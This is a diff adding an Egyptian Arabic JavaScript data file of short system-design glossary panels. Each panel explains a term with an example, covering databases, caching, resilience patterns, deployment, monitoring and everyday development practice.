+              'نسخة (أو أكثر) من الداتابيز بتستقبل نسخ التغييرات وتخدم القراءة بس، فبتوزّع حمل القراءة. فيها تأخير بسيط في النسخ (replication lag) فلازم ما تعتمدش عليها في قراءة حصلت للتو.',
+              'التقارير والبحث بيتقروا من replica، والكتابة على الأساسي.'),
+            P('Normalization', 'التطبيع',
+              'تقسيم البيانات لجدولات مترابطة عشان كل معلومة تتخزن مرة واحدة، فتقل التكرار والتعارض. لما القراءة تبقى أهم من الاتساق بتلجأ للتطبيع العكسي (denormalization).',
+              'اسم العميل في جدول customers، والأوردرات بتشاور عليه بـ `customer_id` بدل تكرار الاسم في كل أوردر.'),
+            P('Transactions', 'المعاملات',
+              'مجموعة عمليات بتتنفذ كلها أو مفيش ولا واحدة (atomicity)، ومستويات العزل بتحدد إيه اللي بيظهر لغيرك في النص. ده اللي بيمنع خصم الفلوس من غير إضافة الرصيد.',
+              'تحويل بنكي = خصم من حساب وإضافة للتاني في transaction واحدة؛ لو الإضافة فشلت، الخصم بيترجع.')
+          ]
+        },
+        {
+          n: 2,
+          title: 'الصيانة والبيانات',
+          panels: [
+            P('Migrations', 'ترحيل قاعدة البيانات',
+              'كل تغيير في شكل الجدول بيتكتب كملف migration مرقّم وبيتطبّق بالترتيب على كل بيئة. كده السكيمة بتتزامن بين التطوير والإنتاج ومعاك نسخة تاريخية.',
+              'إضافة عمود `phone` لجدول المستخدمين = ملف `0042_add_phone.sql` بيشتغل في staging وبعدين production.'),
+            P('Backups', 'النسخ الاحتياطي',
+              'نسخة دورية من البيانات، والأهم إنك تجرّب ترجّعها (restore) فعليًا. النسخة اللي ما اتجربتش ما تعتبرش نسخة. لازم تحدد RPO (قد إيه بيانات تقدر تخسر) وRTO (قد إيه وقت تقدر تقف).',
+              'نسخة يومية كاملة + نسخ الـ WAL كل دقيقة، واختبار استرجاع كل شهر على بيئة منفصلة.'),
+            P('Soft Deletes', 'الحذف المنطقي',
+              'بدل ما تمسح الصف، تحدد عمود `deleted_at` وتستبعده من الاستعلامات. بتحافظ على التاريخ والمراجع، لكن لازم تتذكر تستبعده في كل استعلام وتعمل تنظيف دوري.',
+              'حذف أوردر بيحدد `deleted_at`، فيختفي من الواجهة لكن التقارير والمراجعة بتفضل شايفاه.'),
+            P('Race Conditions', 'حالات التزاحم',
+              'عمليتين بيقروا نفس القيمة في نفس اللحظة ويحدّثوها، فآخر واحد بيكسب والتاني بيضيع. الحل: قفل (lock) أو تحديث شرطي أو عملية ذرية في الداتابيز.',
+              'رصيد 100، طلبين بيسحبوا 80 في نفس اللحظة: من غير `UPDATE ... WHERE balance >= 80` الاتنين بينجحوا والرصيد يبقى سالب.')
+          ]
+        }
+      ]
+    },
+    {
+      id: 'perf',
+      name: 'الأداء والتوسع',
+      sub: 'توزيع الحمل، الكاش، والمرونة لما الأجزاء تبدأ تفشل',
+      parts: [
+        {
+          n: 1,
+          title: 'توزيع الحمل والحماية',
+          panels: [
+            P('Load Balancing', 'موازنة الحمل',
+              'توزيع الطلبات على أكتر من سيرفر حسب خوارزمية (round robin أو أقل اتصالات)، مع فحص صحة (health check) بيشيل السيرفر الواقع من الخدمة. لو الجلسة stateful لازم sticky sessions أو جلسة مشتركة في Redis.',
+              '3 سيرفرات ورا موازن، واحد وقع، فالباقي بياخد الحمل كله والزائر مايحسش.'),
+            P('Rate Limiting', 'تحديد المعدل',
+              'حد أقصى لعدد الطلبات لكل مستخدم أو IP في نافذة زمنية، بيحمي من الإساءة والتكلفة الزيادة. التطبيق الشائع: خوارزمية token bucket أو sliding window في Redis.',
+              '100 طلب في الدقيقة لكل مستخدم، واللي يعديها بياخد 429 مع `Retry-After`.'),
+            P('Horizontal vs Vertical Scaling', 'التوسع الأفقي والرأسي',
+              'الرأسي: سيرفر أقوى (ذاكرة ومعالج أكتر) وسهل لكن ليه سقف وتكلفته عالية. الأفقي: سيرفرات أكتر وده بيحتاج التطبيق يبقى stateless وبيتحمل الفشل.',
+              'بدل سيرفر بـ 64 جيجا، خمسة سيرفرات بـ 16 جيجا ورا موازن حمل.'),
+            P('Timeouts', 'مهلة الانتظار',
+              'كل نداء خارجي لازم يكون له سقف وقت، وإلا الطلبات تتكدس وتفضي الموارد. المهلة بتتدرج: أقصر للاتصالات الداخلية، وأطول شوية للخدمات الخارجية.',
+              'نداء لمزوّد دفع بمهلة 10 ثواني، وبعدها الطلب بيفشل بشكل محترم بدل ما يعلّق السيرفر.')
+          ]
+        },
+        {
+          n: 2,
+          title: 'الكاش',
+          panels: [
+            P('Caching', 'التخزين المؤقت',
+              'تخزين نتيجة غالية (استعلام أو نداء API) في مكان سريع (ذاكرة أو Redis أو CDN) لفترة، فتقليل الشغل والتكلفة. أنواعه: cache-aside، write-through، write-behind.',
+              'صفحة المنتجات بتتحسب مرة وتتخزن 60 ثانية، فبدل 1000 استعلام في الدقيقة يبقى 17.'),
+            P('Cache Invalidation', 'إبطال الكاش',
+              'إمتى الكاش يترمي؟ بمدة صلاحية (TTL)، أو لما البيانات تتغير تمسح المفتاح المرتبط. الجزء الصعب إن الكاش الموزّع لازم يتبطل في كل الأماكن.',
+              'تعديل سعر منتج بيبعت أمر حذف لمفتاح المنتج في Redis، فالنسخة القديمة ما تظهرش تاني.'),
+            P('CDN', 'شبكة توصيل المحتوى',
+              'نسخ من الملفات الثابتة (صور، JS، CSS) على سيرفرات قريبة جغرافيًا من المستخدم، فبتقلّل زمن التحميل والحمل على أصلك. بتتحكم فيها بالـ cache headers.',
+              'صورة من 2 ميجا بتتحمّل من نسخة في فرانكفورت بدل سيرفرك في أمريكا.')
+          ]
+        },
+        {
+          n: 3,
+          title: 'المرونة عند الفشل',
+          panels: [
+            P('Idempotency', 'العمليات القابلة للتكرار',
+              'العملية idempotent لو تنفيذها مرة أو عشر مرات بيدّي نفس النتيجة. مهمة في الدفع والطلبات، وبتتنفذ بمفتاح idempotency بيمنع التنفيذ المزدوج.',
+              'العميل بيبعت نفس الـ `Idempotency-Key` مرتين بعد timeout، والسيرفر بيرجع نفس نتيجة العملية الأولى بدل ما يخصم مرتين.'),
+            P('Exponential Backoff', 'التراجع الأسي',
+              'لما نداء يفشل، استنى وقت أطول في كل محاولة (1s ثم 2s ثم 4s...) مع عشوائية صغيرة (jitter) عشان ما تعملش عاصفة على الخدمة المتعثرة. وحدد عدد محاولات.',
+              'إعادة إرسال إيميل فشل: 1 ثم 2 ثم 4 ثم 8 ثواني، وبعد 5 محاولات بيتسجل كفشل نهائي.'),
+            P('Circuit Breakers', 'قاطع الدائرة',
+              'لو خدمة بتفشل بشكل متكرر، القاطع بيفتح ويرفض الطلبات فورًا بدل ما يستنى timeout كل مرة، وبعد فترة بيجرب يعدّي طلب (half-open) ويقفل لو نجح.',
+              'خدمة إرسال SMS واقعة، فالنظام بيسجل الرسالة في queue ويرجّع للمستخدم «هنبعتلك قريبًا» بدل ما يعلّق.'),
+            P('Graceful Degradation', 'التدهور اللطيف',
+              'لما جزء يقع، النظام يفضل شغال بوظائف أقل بدل ما يقع كله. الأجزاء غير الحرجة تتشال مؤقتًا والأساسي يكمل.',
+              'التوصيات الشخصية وقعت، فالصفحة الرئيسية بتعرض المنتجات الأكثر مبيعًا بدلًا منها.')
+          ]
+        },
+        {
+          n: 4,
+          title: 'القياس',
+          panels: [
+            P('Load Testing', 'اختبار الحمل',
+              'توليد حمل شبيه بالحقيقي (k6 أو JMeter أو Locust) لمعرفة نقطة الانكسار والـ p95 وp99 قبل الإطلاق. بيكشف الاختناقات في الداتابيز والتوصيلات.',
+              'اختبار 500 مستخدم متزامن كشف إن الداتابيز بتقع عند 200 طلب في الثانية.'),
+            P('Profiling', 'تحليل الأداء',
+              'قياس فين الوقت بيتصرف جوه الكود سطر بسطر أو دالة بدالة، بدل التخمين. بيوريك الدالة اللي واخدة 80% من الوقت.',
+              'الـ profiler بيقول إن 70% من وقت الطلب في تحويل تاريخ — الحل تخزينه جاهز.'),
+            P('Memory Leaks', 'تسريب الذاكرة',
+              'ذاكرة بتتخصص ومش بتتحرر، فالاستهلاك بيزيد لحد ما العملية تقع. أشهر أسبابها listeners أو caches أو intervals مش بتتقفل.',
+              'سيرفر بيقع كل 3 أيام وذاكرته بتزيد خط مستقيم — السبب cache في الذاكرة بيكبر بلا حد.'),
+            P('Performance Budgets', 'ميزانية الأداء',
+              'حدود واضحة للسرعة وحجم الصفحة (مثلًا LCP أقل من 2.5 ثانية وJS أقل من 200 كيلوبايت) بتتحط من الأول وبتتفلتر بيها أي إضافة جديدة.',
+              'إضافة مكتبة 90 كيلوبايت بترفض في المراجعة لأنها بتعدي الميزانية.'),
+            P('Uptime Monitoring', 'مراقبة التوفر',
+              'فحص دوري من أماكن مختلفة للخدمة والـ API والموقع، مع تنبيه لما توقف. بيكشف المشاكل اللي المستخدمين بيحسوها قبل ما يشتكوا.',
+              'فحص كل دقيقة لـ `/health` ومنبه لو 3 فحوص ورا بعض فشلت.')
+          ]
+        }
+      ]
+    },
+    {
+      id: 'ops',
+      name: 'التشغيل والنشر (Ops)',
+      sub: 'من الكود على جهازك للسيرفر، والعمليات اللي بتشتغل في الخلفية',
+      parts: [
+        {
+          n: 1,
+          title: 'النشر والبنية',
+          panels: [
+            P('Docker', 'كونتينرات',
+              'بيحزم التطبيق مع كل اعتمادياته في صورة واحدة بتشتغل بنفس الشكل في أي مكان. الفرق عن الـ VM إنه بيشارك نواة النظام فبيبقى أخف وأسرع في التشغيل.',
+              '`docker build` بيطلع صورة للتطبيق، و`docker run` بيشغّلها على لابتوب المطوّر وعلى السيرفر بنفس النتيجة.'),
+            P('CI/CD', 'التكامل والتسليم المستمر',
+              'CI: كل push بيشغّل فحص واختبارات تلقائيًا. CD: بناء الأرتيفاكت ونشره على بيئة الاختبار أو الإنتاج بشكل آلي ومتكرر بدل خطوات يدوية.',
+              'push على main → اختبارات → بناء صورة → نشر على staging → موافقة → نشر على production.'),
+            P('Infrastructure as Code', 'البنية ككود',
+              'تعريف السيرفرات والشبكات وقواعد البيانات في ملفات (Terraform أو CloudFormation) بدل الكليكات في لوحة التحكم. كده البنية قابلة للمراجعة والتكرار والرجوع.',
+              'بيئة جديدة كاملة بتتعمل بأمر `terraform apply` من نفس الملفات اللي عملت الإنتاج.'),
+            P('Staging Environment', 'بيئة الاختبار',
+              'نسخة شبه مطابقة للإنتاج ببيانات تجريبية، بتختبر فيها النشر والمهاجرات قبل المستخدمين الحقيقيين. لازم تكون قريبة من الإنتاج فعلًا وإلا الاختبار مالوش قيمة.',
+              'نسخة جديدة بتتنشر على staging أول يوم، وبعد اختبارها تروح production.'),
+            P('Feature Flags', 'مفاتيح الميزات',
+              'تشغيل أو إيقاف ميزة من غير نشر كود جديد، وتدريج الإطلاق لنسبة من المستخدمين. مفيدة كمان كـ kill switch لو حصلت مشكلة.',
+              'ميزة جديدة متاحة لـ 5% من المستخدمين، ولما الأخطاء تزيد بتتقفل من اللوحة فورًا.')
+          ]
+        },
+        {
+          n: 2,
+          title: 'العمليات غير المتزامنة',
+          panels: [
+            P('Message Queues', 'طوابير الرسائل',
+              'بدل ما الطلب يستنى مهمة تقيلة، بيحط رسالة في طابور ويرد فورًا، وعامل (worker) بياخد الرسالة ويعالجها. كده الخدمات بتتفكك وتتحمل الضغط والتوقف.',
+              'رفع صورة: الطلب بيرجع «تم» فورًا، والصورة بتتصغّر في الخلفية عن طريق queue.'),
+            P('Background Jobs', 'المهام في الخلفية',
+              'أي شغل مش لازم يخلص قبل الرد: إرسال إيميلات، تقارير، معالجة فيديو، مزامنة بيانات. بيتشغّل في عمليات منفصلة عشان ما يبطّئش طلبات المستخدم.',
+              'بعد إنشاء الحساب، إيميل الترحيب بيتشغّل كـ job مش جوه طلب التسجيل.'),
+            P('Cron Jobs', 'المهام المجدولة',
+              'مهام بتتكرر بجدول زمني (كل ساعة، كل يوم 2 صباحًا). لازم تكون آمنة لو اشتغلت مرتين، ولها timeout ومراقبة وتنبيه لو ما اشتغلتش.',
+              'تقرير يومي بيتجمّع 2 صباحًا ويتبعت للإدارة، ولو فشل بيوصل تنبيه.'),
+            P('Pub/Sub', 'النشر والاشتراك',
+              'منتج بيبعت حدث لقناة، وكل الخدمات المشتركة بتستلمه من غير ما المنتج يعرفهم. نمط مناسب لما عدة أجزاء تحتاج تعرف إن حاجة حصلت.',
+              'حدث `order.paid` بيتستلم منه خدمة الشحن وخدمة المحاسبة وخدمة الإشعارات كل واحدة لوحدها.')
+          ]
+        },
+        {
+          n: 3,
+          title: 'المراقبة والاستمرارية',
+          panels: [
+            P('Health Checks', 'فحوص الصحة',
+              'نقطة في التطبيق بترد بسرعة لو التطبيق قادر يخدم (وبتفحص الداتابيز والاعتماديات الحرجة). الموازن والمنصة بيعتمدو عليها عشان يبعدوا النسخة المريضة.',
+              '`GET /health` بيرجع 200 لو التطبيق والداتابيز تمام، و503 لو الداتابيز مش متاحة.'),
+            P('Graceful Shutdown', 'الإغلاق الآمن',
+              'لما السيرفر بيتوقف (نشر جديد أو تقليص)، بيبطّل استقبال طلبات جديدة ويخلّص اللي شغال عليه قبل ما يقفل، بدل ما يقطع الطلبات.',
+              'أثناء النشر، الطلبات الجارية بتخلص في 20 ثانية وبعدها العملية بتقفل.'),
+            P('Logging', 'السجلات',
+              'تسجيل الأحداث المهمة بمستويات (debug، info، warn، error) عشان تعرف إيه اللي حصل في الإنتاج. ما تسجّلش أسرار أو بيانات شخصية.',
+              'كل طلب بيتسجل بمعرّفه ومساره وحالته ومدته، من غير الباسورد أو التوكن.'),
+            P('Structured Logging', 'السجلات المنظمة',
+              'السجل بيتكتب كـ JSON بحقول ثابتة بدل نص حر، فتقدر تفلتر وتجمع بسهولة في أدوات البحث. أساس أي مراقبة جدية.',
+              '`{"level":"error","route":"/pay","status":502,"ms":1203,"req_id":"abc"}` بدل «حصل خطأ في الدفع».'),
+            P('Monitoring', 'المراقبة',
+              'قياس مستمر لمؤشرات النظام (زمن الاستجابة، معدل الأخطاء، الحمل، الطوابير) على لوحات (Grafana أو Datadog) عشان تشوف الاتجاه قبل ما يبقى حادثة.',
+              'لوحة بتوضح p95 للاستجابة ومعدل 5xx كل دقيقة.'),
+            P('Alerting', 'التنبيهات',
+              'قواعد بتنبّه الفريق لما مؤشر يعدي حد أو مدة معينة، مع تصنيف الخطورة وتوجيه للشخص المسؤول. تنبيهات كتير كاذبة بتخلي الفريق يتجاهلها.',
+              'تنبيه لو معدل 5xx عدّى 2% لمدة 5 دقايق، مش على كل خطأ منفرد.'),
+            P('Distributed Tracing', 'التتبع الموزع',
+              'معرّف واحد للطلب بيتنقل بين كل الخدمات، فتشوف الرحلة كاملة وأي خدمة واخدة الوقت. ضروري في الأنظمة الميكروسيرفس.',
+              'طلب `/checkout` خد 1.8 ثانية: 1.2 منهم في خدمة الدفع و0.2 في الداتابيز.'),
+            P('Error Tracking', 'تتبع الأخطاء',
+              'أداة (Sentry مثلًا) بتجمع الاستثناءات مع الـ stack trace وعدد التكرار والمتصفح، فتعرف الأخطاء اللي المستخدمين بيقابلوها فعلًا وترتبها بالأثر.',
+              'خطأ واحد في الدفع اتكرر 300 مرة في ساعة ووصل كأولوية أولى.'),
+            P('Disaster Recovery', 'التعافي من الكوارث',
+              'خطة لما يقع جزء كبير: مين بيعمل إيه، فين النسخ، وإزاي ترجّع الخدمة في وقت محدد. بتتحدد بـ RTO (مدة التوقف المقبولة) وRPO (أقصى فقد بيانات).',
+              'خطة بترجّع الخدمة على منطقة تانية في أقل من ساعة مع فقد بيانات أقل من 5 دقايق.'),
+            P('Cost Monitoring', 'مراقبة التكلفة',
+              'متابعة تكلفة السيرفرات والتخزين والطلبات الخارجة، وتنبيه عند الزيادة غير المتوقعة. كثير من فواتير السحابة سببها استعلامات مكررة أو تخزين غير مستخدم.',
+              'تنبيه شهري لو التكلفة زادت 20% عن المتوسط، وبيكشف استعلام خرج عن الحد.')
+          ]
+        }
+      ]
+    },
+    {
+      id: 'app',
+      name: 'مهارات التطوير اليومية',
+      sub: 'الحاجات اللي بتفرق في شغلك اليومي أكتر من أي تقنية جديدة',
+      parts: [
+        {
+          n: 1,
+          title: 'الكود والتنظيم',
+          panels: [
+            P('Environment Variables', 'متغيرات البيئة',
+              'إعدادات بتختلف بين البيئات (مفاتيح، روابط داتابيز، مفاتيح API) بتتقرأ من البيئة مش من الكود. الملف اللي فيه القيم الحقيقية ما يترفعش على Git.',
+              'نفس الكود بيشتغل على staging وproduction والفرق بس في `.env`.'),
+            P('Concurrency', 'التزامن',
+              'تنفيذ أكتر من مهمة في نفس الوقت — إما توازي حقيقي (threads/processes) أو تبديل بين مهام (async). المسابقة على موارد مشتركة هي مصدر معظم أخطاء التزامن.',
+              'سيرفر بيخدم 100 طلب في نفس الوقت لازم يبقى آمن على العدادات والملفات المشتركة.'),
+            P('Async / Await', 'البرمجة غير المتزامنة',
+              'طريقة لكتابة كود غير متزامن بشكل يشبه الكود المتسلسل: بتوقف الدالة عند await من غير ما تقفل الـ thread، فالسيرفر يخدم طلبات تانية.',
+              '`await fetch(...)` في Node بتسيب السيرفر يخدم طلبات تانية وهي مستنية الرد.'),
+            P('Debugging', 'تنقيح الأخطاء',
+              'مهارة إنك تلاقي السبب مش الأعراض: تقرأ الـ stack trace، تعيد إنتاج المشكلة بأقل خطوات، تضيف سجلات، وتشك في آخر تغيير.',
+              '«الصفحة بيضاء» → افتح console، شوف الخطأ، اتبع الملف والسطر، افحص القيمة اللي جاية null.'),
+            P('Technical Debt', 'الدين التقني',
+              'اختصارات مقصودة بتوفر وقت دلوقتي وبتكلّف أكتر بعدين. مش مشكلة في حد ذاتها، المشكلة إنها تتنسى — لازم تتسجل وتتراجع.',
+              'حل سريع لربط الدفع اتسجل في الباك لوج، وبعد شهرين اتعمل بشكل صحيح.')
+          ]
+        },
+        {
+          n: 2,
+          title: 'الشغل الجماعي والجودة',
+          panels: [
+            P('Code Review', 'مراجعة الكود',
+              'قراءة كود زميلك قبل الدمج للتحقق من الصحة والوضوح والأمان، ونقل المعرفة داخل الفريق. المراجعة الجيدة بتسأل عن النية والحدود مش عن الذوق.',
+              '«إيه اللي يحصل لو المستخدم بعت القيمة دي مرتين؟» بدل «أنا بكتبها بطريقة تانية».'),
+            P('Branching Strategy', 'استراتيجية الفروع',
+              'طريقة تنظيم الفروع: trunk-based (فروع قصيرة جدًا) أو Git Flow (فروع ميزات وإصدارات). الأساس إن الفروع تبقى قصيرة والددمج متكرر.',
+              'كل ميزة في فرع بيقعد يومين بالكتير، وبعدها PR ومراجعة ودمج على main.'),
+            P('Automated Testing', 'الاختبار الآلي',
+              'اختبارات بتشتغل تلقائيًا مع كل تغيير عشان تكتشف الكسر بدل ما المستخدم يكتشفه. القيمة الحقيقية في إنها تخليك تعدّل الكود بثقة.',
+              'كل push بيشغّل الاختبارات، ولو حاجة كسرت الـ PR بيتوقف قبل الدمج.'),
+            P('Unit vs Integration vs E2E', 'أنواع الاختبارات',
+              'Unit: دالة أو وحدة لوحدها بسرعة. Integration: أجزاء بتتكلم مع بعض (API + داتابيز). E2E: المسار كامل من واجهة المستخدم. الأغلبية unit مع integration للمسارات الحرجة.',
+              'هرم الاختبارات: اختبارات unit كتير، integration أقل، وE2E لمسارات زي تسجيل الدخول والدفع.')
+          ]
+        },
+        {
+          n: 3,
+          title: 'التجربة والوصول',
+          panels: [
+            P('Reading Documentation', 'قراءة التوثيق',
+              'معظم وقتك هتقضيه في قراءة توثيق ومراجع. المهارة إنك توصل للمعلومة الصح بسرعة وتعرف حدود الإصدار اللي بتستخدمه، مش تعتمد على إجابات قديمة.',
+              'قبل ما تسأل عن إعداد مكتبة، افتح توثيقها الرسمي للإصدار اللي في مشروعك.'),
+            P('Accessibility', 'إمكانية الوصول',
+              'الموقع يبقى قابل للاستخدام بالكيبورد وقارئ الشاشة، بتباين ألوان كافي ونصوص بديلة للصور وعناوين منظمة. كمان بتحسّن الـ SEO والتجربة للكل.',
+              'كل صورة ليها `alt`، وكل زرار متاح بالكيبورد، والتباين 4.5:1 على الأقل.'),
+            P('Mobile Responsiveness', 'التوافق مع الموبايل',
+              'التصميم يتكيّف مع عرض الشاشة: تخطيط مرن، صور مناسبة، وخطوط وأزرار بحجم يتلمس. الأغلبية العظمى من المستخدمين على الموبايل.',
+              'شبكة من 3 أعمدة على الديسكتوب بتتحول لعمود واحد على موبايل بعرض 390 بكسل.')
+          ]
+        }
+      ]
+    }
+
+];
+
+  /* ترقيم اللوحات جوه كل جزء */
+  D.summaries.sysdesign.forEach(function (g) {
+    g.parts.forEach(function (part) {
+      part.panels.forEach(function (p, i) { p.n = i + 1; });
+    });
+  });
+})();
